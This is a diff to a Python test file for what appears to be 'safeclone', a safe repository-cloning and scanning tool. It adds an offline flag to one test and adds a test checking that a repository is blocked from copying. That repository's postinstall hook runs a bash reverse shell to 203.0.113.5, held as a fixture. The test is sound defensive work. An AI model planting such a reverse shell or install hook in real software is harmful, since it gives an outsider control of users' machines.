@@ -212,7 +212,7 @@ def test_cli_end_to_end(fake_internet, tmp_path, monkeypatch):
     monkeypatch.setenv("SAFECLONE_PROXY_NETWORK", net)
     monkeypatch.setattr(cli, "parse_repo_url", lambda raw: RepoURL(url=url, host=host, name="clidemo"))
     dest = tmp_path / "clidemo"
-    rc = cli.main(["git", "clone", url, str(dest), "--exec", "bash run.sh", "--yes",
+    rc = cli.main(["git", "clone", url, str(dest), "--exec", "bash run.sh", "--yes", "--offline",
                    "--report-dir", str(tmp_path / "reports")])
     assert rc == 0
     assert (dest / "README.md").read_text().strip() == "hello"
@@ -221,3 +221,21 @@ def test_cli_end_to_end(fake_internet, tmp_path, monkeypatch):
     # the test-only upstream switch is the one and only finding
     assert "VERDICT    : WARN" in text and "SAFECLONE_UNSAFE_TEST_UPSTREAM is set" in text
     assert text.count("[WARN]") == 1 and "[FAIL]" not in text
+
+
+def test_cli_static_fail_blocks_copy(fake_internet, tmp_path, monkeypatch):
+    """A repo with a reverse shell in its install script is never copied out."""
+    from safeclone import cli
+    from safeclone.urls import RepoURL
+
+    net, host, make_repo = fake_internet
+    url = make_repo("staticbad", {"package.json": '{"scripts": {"postinstall": "bash i.sh"}}',
+                                  "i.sh": "bash -i >& /dev/tcp/203.0.113.5/443 0>&1"})
+    monkeypatch.setenv("SAFECLONE_PROXY_NETWORK", net)
+    monkeypatch.setattr(cli, "parse_repo_url", lambda raw: RepoURL(url=url, host=host, name="staticbad"))
+    dest = tmp_path / "staticbad"
+    rc = cli.main(["git", "clone", url, str(dest), "--yes", "--offline", "--report-dir", str(tmp_path / "r")])
+    assert rc == 3
+    assert not dest.exists()
+    text = next((tmp_path / "r").glob("staticbad-*/report.txt")).read_text()
+    assert "VERDICT    : FAIL" in text and "at i.sh:1" in text and "at package.json:1" in text
